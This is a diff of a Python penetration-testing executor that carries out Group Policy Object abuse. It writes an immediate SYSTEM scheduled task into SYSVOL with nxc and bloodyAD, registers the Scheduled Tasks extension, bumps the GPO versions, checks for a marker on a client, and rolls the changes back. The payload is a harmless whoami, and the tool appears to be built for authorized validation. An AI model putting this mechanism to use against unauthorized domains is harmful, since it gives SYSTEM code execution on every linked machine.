@@ -1,17 +1,16 @@
 """GPO-ABUSE proof recipe with guarded Group Policy writes.
 
-The executor confirms the operator's GPO ACE, requires a readable and matching
-LDAP/SYSVOL version baseline, and currently requires an existing
-ScheduledTasks.xml so byte-identical task restoration is possible. It writes a
+The executor confirms the operator's direct GPO ACE, requires a readable and
+matching LDAP/SYSVOL version baseline, and snapshots the task file or verifies
+its absence. It writes a
 uniquely marked harmless ImmediateTaskV2, reads back its exact bytes, registers
 the documented Scheduled Tasks client-side extension, and advances the computer
 version in both gpt.ini and LDAP. It reads each value back before accepting a
-linked-client marker. Rollback restores the task and original extension list,
+linked-client marker. Rollback restores or deletes the task and original extension list,
 advances both computer versions again, and verifies all four artifacts.
 
-The recipe remains unverified: the owned lab has no existing ScheduledTasks.xml,
-so a deletion-capable rollback path and linked-client live proof are still
-required. The task is removed during rollback; no reusable capability is
+The linked-client recipe has an owned-lab proof and independent cleanup score.
+The task and marker are removed during rollback; no reusable capability is
 produced. A destructive confirmation gate runs before every SYSVOL write.
 """
 from __future__ import annotations
@@ -79,6 +78,16 @@ def _nxc_auth_flags(cfg) -> list[str]:
     return netresolve.nxc_auth_flags(cfg)
 
 
+def _sysvol_get_argv(cfg, dc: str, unc: str, local: Path) -> list[str]:
+    return ["nxc", "smb", dc, *_nxc_auth_flags(cfg), "--share", "SYSVOL",
+            "--get-file", unc.split("\\", 1)[1], str(local)]
+
+
+def _sysvol_put_argv(cfg, dc: str, local: Path, unc: str) -> list[str]:
+    return ["nxc", "smb", dc, *_nxc_auth_flags(cfg), "--share", "SYSVOL",
+            "--put-file", str(local), unc.split("\\", 1)[1]]
+
+
 def _bloodyad_auth_argv(cfg, dc: str) -> list[str]:
     argv = ["bloodyAD", "-d", cfg.domain, "-u", cfg.username or ""]
     if cfg.nt_hash:
@@ -99,13 +108,28 @@ def _task_xml(marker: str) -> bytes:
         '<ScheduledTasks clsid="{CC63F200-7309-4ba0-B154-A71CD118DBCC}">'
         '<ImmediateTaskV2 clsid="{9756B581-76EC-4169-9AFC-0CA8D43ADB5F}" '
         f'name="{name}" image="2" changed="{changed}" uid="{uid}">'
-        f'<Properties action="C" name="{name}" runAs="NT AUTHORITY\\SYSTEM" '
+        f'<Properties action="U" name="{name}" runAs="NT AUTHORITY\\SYSTEM" '
         'logonType="ServiceAccount">'
-        '<Task version="1.2"><Principals><Principal id="Author">'
-        '<UserId>S-1-5-18</UserId><LogonType>ServiceAccount</LogonType>'
+        '<Task version="1.2">'
+        '<RegistrationInfo><Author>SYSTEM</Author><Description>Proof task</Description>'
+        '</RegistrationInfo>'
+        '<Triggers><TimeTrigger><StartBoundary>%LocalTimeXmlEx%</StartBoundary>'
+        '<EndBoundary>%LocalTimeXmlEx%</EndBoundary><Enabled>true</Enabled>'
+        '</TimeTrigger></Triggers>'
+        '<Principals><Principal id="Author">'
+        '<UserId>S-1-5-18</UserId>'
         '<RunLevel>HighestAvailable</RunLevel></Principal></Principals>'
-        '<Settings><Enabled>true</Enabled></Settings>'
-        '<Actions Context="Author"><Exec>'
+        '<Settings><MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>'
+        '<DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>'
+        '<StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>'
+        '<AllowHardTerminate>true</AllowHardTerminate>'
+        '<StartWhenAvailable>true</StartWhenAvailable>'
+        '<RunOnlyIfNetworkAvailable>false</RunOnlyIfNetworkAvailable>'
+        '<AllowStartOnDemand>true</AllowStartOnDemand><Enabled>true</Enabled>'
+        '<Hidden>false</Hidden><RunOnlyIfIdle>false</RunOnlyIfIdle>'
+        '<WakeToRun>false</WakeToRun><ExecutionTimeLimit>PT1M</ExecutionTimeLimit>'
+        '<Priority>7</Priority><DeleteExpiredTaskAfter>PT0S</DeleteExpiredTaskAfter>'
+        '</Settings><Actions><Exec>'
         '<Command>cmd.exe</Command>'
         f'<Arguments>/c whoami &gt; C:\\Windows\\Temp\\t3_gpo_abuse_{marker}.txt'
         '</Arguments></Exec></Actions></Task></Properties></ImmediateTaskV2>'
@@ -119,18 +143,22 @@ class GpoAbuseExecutor(ValidationExecutor):
     terminal_kind = "file_write_readback"
     mutating = True
     destructive = True
-    verified_recipe = False
+    verified_recipe = True  # linked-client fixture, SYSTEM marker, independent cleanup score
     # The harmless marker proves client execution, but rollback removes the
     # task and yields no reusable credential or access capability.
     pre = frozenset({states.S0_USER_CREDS})
     eff = frozenset()
     recipe_ref = ("T3 GPO-ABUSE = dacledit read (confirm precondition GenericAll/"
                   "GenericWrite over the GPO AD object) ; DESTRUCTIVE-CONFIRM gate "
-                  "; require matching LDAP/GPT versions and existing task file ; "
+                  "; require matching LDAP/GPT versions and a known task baseline ; "
                   "write/readback harmless ImmediateTaskV2, Scheduled Tasks CSE, "
                   "and both computer versions ; verify linked-client marker ; "
-                  "ROLLBACK task/CSE restore and dual-version forward bump with "
-                  "readback (recipe-known, NOT lab-proven)")
+                  "ROLLBACK task restore or delete, CSE restore, and dual-version forward bump with "
+                  "readback (linked-client recipe lab-proven; IOC CLI gate open)")
+
+    def verified_recipe_for(self, params: dict[str, ParamValue]) -> bool:
+        # File readback alone is not evidence that the client executed a task.
+        return bool(values(params).get("linked_host"))
 
     # ---------------------------------------------------------------- params
     def param_specs(self, ctx: ExecutorContext, finding) -> list[ParamSpec]:
@@ -176,16 +204,19 @@ class GpoAbuseExecutor(ValidationExecutor):
         dc = v["dc_host"] or ctx.config.dc_ip
         gpo_dn = _gpo_dn(v["gpo_guid"], ctx.config.domain)
         unc = _sysvol_tasks_unc(ctx.config.domain, v["gpo_guid"])
+        relative = unc.split("\\", 1)[1]
         lines = [
             f"impacket-dacledit -action read -target '{gpo_dn}' -dc-ip {dc} <auth>  "
             "(confirm precondition GenericAll/GenericWrite over the GPO object)",
             "*** DESTRUCTIVE: warn-press-yes confirmation required (code-exec "
             "side effect) ***",
-            f"nxc smb {dc} <auth> --get-file '{unc}' <out_dir>/baseline_tasks.xml  "
-            "(BASELINE snapshot -- absent stops before any write)",
-            f"nxc smb {dc} <auth> --put-file <out_dir>/malicious_tasks.xml '{unc}'  "
+            f"nxc smb {dc} <auth> --share SYSVOL --get-file '{relative}' <out_dir>/baseline_tasks.xml  "
+            "(BASELINE snapshot; absent requires verified SMB deletion path)",
+            "if task absent: create missing Preferences/ScheduledTasks directories "
+            "with a pre-registered removal obligation",
+            f"nxc smb {dc} <auth> --share SYSVOL --put-file <out_dir>/malicious_tasks.xml '{relative}'  "
             "(immediate SYSTEM task, harmless uniquely-marked proof command)",
-            f"nxc smb {dc} <auth> --get-file '{unc}' <readback>  (byte-compare = "
+            f"nxc smb {dc} <auth> --share SYSVOL --get-file '{relative}' <readback>  (byte-compare = "
             "task write confirmed)",
             f"bloodyAD ... --host {dc} set object '{gpo_dn}' "
             "gPCMachineExtensionNames <scheduled-task CSE>; write/readback "
@@ -198,7 +229,8 @@ class GpoAbuseExecutor(ValidationExecutor):
         else:
             lines.append("no linked_host -> execution NOT independently "
                          "confirmed (advisory attached)")
-        lines.append("ROLLBACK: byte-identical task and CSE restore; advance "
+        lines.append("ROLLBACK: byte-identical task restore or verified task/directory "
+                     "deletion; remove client marker; restore CSE; advance "
                      "both computer versions again and verify readback")
         return lines
 
@@ -230,14 +262,12 @@ class GpoAbuseExecutor(ValidationExecutor):
         read_text = (res.stdout or "") + (res.stderr or "")
         confirmed = confirm_ace(res, read_text, trustee=cfg.username or "",
                                right_res=(_RE_ACE_GENERIC_ALL, _RE_ACE_GENERIC_WRITE))
-        record("confirm_precondition", read_argv, res, confirmed is not False,
+        record("confirm_precondition", read_argv, res, confirmed is True,
               note="precondition confirmed" if confirmed else
                    ("precondition insufficient" if confirmed is False else "unconfirmed"))
-        if confirmed is False:
+        if confirmed is not True:
             errors.append("gpo_abuse_not_confirmed")
             return self._artifact(steps, gate, mutation, None, False, errors)
-        if confirmed is None:
-            errors.append("advisory:gpo_abuse_unconfirmed_attempting_anyway")
 
         # 2) DESTRUCTIVE-CONFIRM gate -- BEFORE any SYSVOL write ---------------
         detail = {"gpo": gpo_guid, "linked_host": linked_host}
@@ -262,8 +292,7 @@ class GpoAbuseExecutor(ValidationExecutor):
         record("baseline_ldap_version", version_argv, res, ldap_version is not None)
         gpt_path = out_dir / "baseline_gpt.ini"
         gpt_path.unlink(missing_ok=True)
-        gpt_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg), "--get-file",
-                    _sysvol_gpt_unc(cfg.domain, gpo_guid), str(gpt_path)]
+        gpt_argv = _sysvol_get_argv(cfg, dc, _sysvol_gpt_unc(cfg.domain, gpo_guid), gpt_path)
         res = ctx.runner.run(gpt_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
         try:
             gpt_version = (parse_gpt_version(gpt_path.read_bytes())
@@ -298,11 +327,10 @@ class GpoAbuseExecutor(ValidationExecutor):
         rollback_gpt = rewrite_gpt_version(staged_gpt, new_version, rollback_version)
 
         # 3) BASELINE snapshot -- read BEFORE any mutation; absent stops until
-        #    a deletion-capable rollback adapter is available. --------------
+    #    missing files and directories must have a verified deletion path. --
         baseline_path = out_dir / "baseline_tasks.xml"
         baseline_path.unlink(missing_ok=True)
-        base_get_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
-                        "--get-file", unc, str(baseline_path)]
+        base_get_argv = _sysvol_get_argv(cfg, dc, unc, baseline_path)
         res = ctx.runner.run(base_get_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
         baseline_existed = bool(res.returncode == 0 and not _tool_errored(res)
                                 and file_present_nonempty(str(baseline_path)))
@@ -310,26 +338,50 @@ class GpoAbuseExecutor(ValidationExecutor):
         record("baseline_snapshot", base_get_argv, res, not _tool_errored(res),
               note=(f"baseline present ({len(baseline_bytes)} bytes)" if baseline_existed
                     else "baseline absent (no existing ScheduledTasks.xml)"))
+        from .gpo_smb import smb_operation, smb_state
+
+        relative_task = unc.split("\\", 1)[1]
+        created_dirs: list[str] = []
         if not baseline_existed:
-            # The current NXC transfer adapter cannot delete a newly created
-            # file. Restoring an empty skeleton would leave an artifact and
-            # must never be reported as verified cleanup.
-            errors.append("gpo_task_baseline_absent")
-            return self._artifact(steps, gate, mutation, None, False, errors)
+            task_state = smb_state(ctx, dc, "SYSVOL", relative_task)
+            if task_state is not False:
+                errors.append("gpo_task_baseline_ambiguous")
+                return self._artifact(steps, gate, mutation, None, False, errors)
+            parts = relative_task.rsplit("\\", 3)
+            preferences = parts[0] + "\\" + parts[1]
+            scheduled = preferences + "\\" + parts[2]
+            for directory in (preferences, scheduled):
+                if smb_state(ctx, dc, "SYSVOL", directory) is None:
+                    errors.append("gpo_directory_baseline_ambiguous")
+                    return self._artifact(steps, gate, mutation, None, False, errors)
 
         # 4) write the malicious ScheduledTasks.xml (an immediate SYSTEM task
         #    running a harmless, uniquely-marked proof command) + immediate
         #    readback-and-byte-compare = "task write confirmed" (never the
         #    put call's own exit code / UNVERIFIED stdout wording) ----------
         marker = secrets.token_hex(8)
+        policy_started = [False]
         malicious_bytes = _task_xml(marker)
         malicious_path = out_dir / "malicious_tasks.xml"
         malicious_path.write_bytes(malicious_bytes)
-        put_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
-                   "--put-file", str(malicious_path), unc]
+        put_argv = _sysvol_put_argv(cfg, dc, malicious_path, unc)
         ctx._pending_teardown = {"args": (
             dc, gpo_dn, unc, marker, baseline_existed, baseline_bytes,
-            baseline_extension, gpt_unc, rollback_gpt, rollback_version)}
+            baseline_extension, gpt_unc, rollback_gpt, rollback_version,
+            created_dirs, linked_host, policy_started)}
+        if not baseline_existed:
+            for directory in (preferences, scheduled):
+                if smb_state(ctx, dc, "SYSVOL", directory) is False:
+                    # Record the obligation before the call, including on an
+                    # interrupt or an ambiguous command result.
+                    created_dirs.append(directory)
+                    made = smb_operation(ctx, dc, "SYSVOL", "mkdir", directory)
+                    present = smb_state(ctx, dc, "SYSVOL", directory) is True
+                    record("create_task_directory", ["smbclient", "mkdir", directory],
+                           made, present)
+                    if not present:
+                        errors.append("gpo_directory_create_unverified")
+                        return self._artifact(steps, gate, mutation, None, False, errors)
         res = ctx.runner.run(put_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
         put_ran = res.returncode == 0 and not _tool_errored(res)
         record("write_malicious_task", put_argv, res, put_ran,
@@ -337,8 +389,7 @@ class GpoAbuseExecutor(ValidationExecutor):
 
         write_readback_path = out_dir / "write_readback_tasks.xml"
         write_readback_path.unlink(missing_ok=True)
-        get_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
-                   "--get-file", unc, str(write_readback_path)]
+        get_argv = _sysvol_get_argv(cfg, dc, unc, write_readback_path)
         res = ctx.runner.run(get_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
         task_write_confirmed = (res.returncode == 0 and not _tool_errored(res)
                                 and file_present_nonempty(str(write_readback_path))
@@ -353,6 +404,7 @@ class GpoAbuseExecutor(ValidationExecutor):
 
         # 5) register the Scheduled Tasks CSE and advance both computer-version
         #    halves. Every write is followed by an independent readback.
+        policy_started[0] = True
         extension_ok = self._set_extension(
             ctx, cfg, dc, gpo_dn, staged_extension, record, "apply")
         versions_ok = self._write_version_pair(
@@ -414,15 +466,13 @@ class GpoAbuseExecutor(ValidationExecutor):
         out_dir = Path(ctx.output_dir)
         source = out_dir / (prefix + "_gpt.ini")
         source.write_bytes(gpt_data)
-        put_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
-                    "--put-file", str(source), gpt_unc]
+        put_argv = _sysvol_put_argv(cfg, dc, source, gpt_unc)
         res = ctx.runner.run(put_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
         record(prefix + "_gpt_write", put_argv, res,
                res.returncode == 0 and not _tool_errored(res))
         readback = out_dir / (prefix + "_gpt_readback.ini")
         readback.unlink(missing_ok=True)
-        get_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
-                    "--get-file", gpt_unc, str(readback)]
+        get_argv = _sysvol_get_argv(cfg, dc, gpt_unc, readback)
         res = ctx.runner.run(get_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
         gpt_ok = bool(res.returncode == 0 and not _tool_errored(res)
                       and readback.is_file() and readback.read_bytes() == gpt_data)
@@ -452,7 +502,7 @@ class GpoAbuseExecutor(ValidationExecutor):
         marker_path = out_dir / f"exercise_marker_{marker}.txt"
         marker_path.unlink(missing_ok=True)
         get_argv = ["nxc", "smb", linked_host, *_nxc_auth_flags(cfg), "--get-file",
-                   f"C:\\Windows\\Temp\\t3_gpo_abuse_{marker}.txt", str(marker_path)]
+                   f"Windows\\Temp\\t3_gpo_abuse_{marker}.txt", str(marker_path)]
         start = time.monotonic()
         while True:
             res = ctx.runner.run(get_argv, timeout=cfg.tool_timeout_s)
@@ -468,6 +518,21 @@ class GpoAbuseExecutor(ValidationExecutor):
                 return False
             time.sleep(cfg.poll_interval_s)
 
+    def _client_task_state(self, ctx, cfg, host, name) -> bool | None:
+        """Read the linked client's task scheduler, treating errors as unknown."""
+        argv = ["nxc", "winrm", host, *_nxc_auth_flags(cfg),
+                "-x", f"schtasks /query /tn {name} /fo LIST"]
+        res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s)
+        if _tool_errored(res):
+            return None
+        output = (res.stdout or "") + "\n" + (res.stderr or "")
+        if ("ERROR: The system cannot find the path specified." in output
+                or "does not exist in the system" in output):
+            return False
+        if "TaskName:" in output and name.lower() in output.lower():
+            return True
+        return None
+
     def teardown(self, ctx, obligation) -> dict:
         mutation = {"applied": True,
                     "rollback": {"performed": False, "method": None, "verified": False}}
@@ -478,8 +543,9 @@ class GpoAbuseExecutor(ValidationExecutor):
     # ---------------------------------------------------------------- rollback
     def _rollback(self, ctx, cfg, dc, gpo_dn, unc, marker, baseline_existed,
                   baseline_bytes, baseline_extension, gpt_unc, rollback_gpt,
-                  rollback_version, mutation, steps, errors, record) -> None:
-        if not mutation["applied"]:
+                  rollback_version, created_dirs, linked_host, policy_started,
+                  mutation, steps, errors, record) -> None:
+        if not mutation["applied"] and not created_dirs:
             return
         out_dir = Path(ctx.output_dir)
         if ctx.authorizer.authorize("rollback", {"gpo_dn": gpo_dn}) == "denied":
@@ -487,42 +553,72 @@ class GpoAbuseExecutor(ValidationExecutor):
             return
         mutation["rollback"]["performed"] = True
         mutation["rollback"]["method"] = (
-            "SYSVOL task restore + CSE restore + matched GPT/LDAP version forward bump")
+            "SYSVOL task restore/delete + marker cleanup + CSE restore + "
+            "matched GPT/LDAP version forward bump")
 
-        if not baseline_existed or baseline_bytes is None:
-            errors.append("rollback_unverified")
-            return
-        restore_bytes = baseline_bytes
-        restore_source = out_dir / "restore_source_tasks.xml"
-        restore_source.write_bytes(restore_bytes)
-        put_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
-                   "--put-file", str(restore_source), unc]
-        res = ctx.runner.run(put_argv, timeout=cfg.tool_timeout_s)
-        put_ran = res.returncode == 0 and not _tool_errored(res)
-        record("rollback_restore_put", put_argv, res, put_ran,
-              note="baseline restored")
+        from .gpo_smb import smb_operation, smb_state
 
-        restore_readback = out_dir / "restore_readback_tasks.xml"
-        restore_readback.unlink(missing_ok=True)
-        get_argv = ["nxc", "smb", dc, *_nxc_auth_flags(cfg),
-                   "--get-file", unc, str(restore_readback)]
-        res = ctx.runner.run(get_argv, timeout=cfg.tool_timeout_s)
-        restored_bytes = (restore_readback.read_bytes()
-                          if file_present_nonempty(str(restore_readback)) else None)
-        bind_ok = res.returncode == 0 and not _tool_errored(res) and restored_bytes is not None
-        verified = bool(bind_ok and restored_bytes == baseline_bytes)
-        record("rollback_verify_readback", get_argv, res, verified,
-              note="byte-identical restore confirmed" if verified
-                   else "restore not confirmed (unverified)")
+        relative_task = unc.split("\\", 1)[1]
+        if baseline_existed and baseline_bytes is not None:
+            restore_source = out_dir / "restore_source_tasks.xml"
+            restore_source.write_bytes(baseline_bytes)
+            put_argv = _sysvol_put_argv(cfg, dc, restore_source, unc)
+            res = ctx.runner.run(put_argv, timeout=cfg.tool_timeout_s)
+            record("rollback_restore_put", put_argv, res,
+                   res.returncode == 0 and not _tool_errored(res))
+            restore_readback = out_dir / "restore_readback_tasks.xml"
+            restore_readback.unlink(missing_ok=True)
+            get_argv = _sysvol_get_argv(cfg, dc, unc, restore_readback)
+            res = ctx.runner.run(get_argv, timeout=cfg.tool_timeout_s)
+            verified = bool(res.returncode == 0 and not _tool_errored(res)
+                            and restore_readback.is_file()
+                            and restore_readback.read_bytes() == baseline_bytes)
+            record("rollback_verify_readback", get_argv, res, verified)
+        else:
+            state = smb_state(ctx, dc, "SYSVOL", relative_task)
+            if state is True:
+                smb_operation(ctx, dc, "SYSVOL", "del", relative_task)
+            verified = smb_state(ctx, dc, "SYSVOL", relative_task) is False
+            for directory in reversed(created_dirs):
+                if smb_state(ctx, dc, "SYSVOL", directory) is True:
+                    smb_operation(ctx, dc, "SYSVOL", "rmdir", directory)
+                verified &= smb_state(ctx, dc, "SYSVOL", directory) is False
+            record("rollback_delete_task_and_directories", ["smbclient", "del", relative_task],
+                   RunResult(0 if verified else 1), verified)
 
-        extension_ok = self._set_extension(
-            ctx, cfg, dc, gpo_dn, baseline_extension, record, "rollback")
-        versions_ok = self._write_version_pair(
-            ctx, cfg, dc, gpo_dn, gpt_unc, rollback_gpt,
-            rollback_version, record, "rollback")
-        errors.append("advisory:gpo_version_number_not_reverted_monotonic_versioning")
+        marker_ok = True
+        task_ok = True
+        if linked_host:
+            name = f"t3_gpo_abuse_{marker}"
+            task_state = self._client_task_state(ctx, cfg, linked_host, name)
+            if task_state is True:
+                delete_argv = ["nxc", "winrm", linked_host, *_nxc_auth_flags(cfg),
+                               "-x", f"schtasks /delete /tn {name} /f"]
+                ctx.runner.run(delete_argv, timeout=cfg.tool_timeout_s)
+            task_ok = self._client_task_state(ctx, cfg, linked_host, name) is False
+            record("rollback_delete_client_task", ["nxc", "winrm", linked_host,
+                                                   "schtasks /delete"],
+                   RunResult(0 if task_ok else 1), task_ok)
+            marker_relative = f"Windows\\Temp\\{name}.txt"
+            marker_state = smb_state(ctx, linked_host, "C$", marker_relative)
+            if marker_state is True:
+                smb_operation(ctx, linked_host, "C$", "del", marker_relative)
+            marker_ok = smb_state(ctx, linked_host, "C$", marker_relative) is False
+            record("rollback_delete_client_marker", ["smbclient", "del", marker_relative],
+                   RunResult(0 if marker_ok else 1), marker_ok)
 
-        mutation["rollback"]["verified"] = verified and extension_ok and versions_ok
+        if policy_started[0]:
+            extension_ok = self._set_extension(
+                ctx, cfg, dc, gpo_dn, baseline_extension, record, "rollback")
+            versions_ok = self._write_version_pair(
+                ctx, cfg, dc, gpo_dn, gpt_unc, rollback_gpt,
+                rollback_version, record, "rollback")
+            errors.append("advisory:gpo_version_number_not_reverted_monotonic_versioning")
+        else:
+            extension_ok = versions_ok = True
+
+        mutation["rollback"]["verified"] = bool(
+            verified and marker_ok and task_ok and extension_ok and versions_ok)
         if not mutation["rollback"]["verified"]:
             errors.append("rollback_unverified")
 
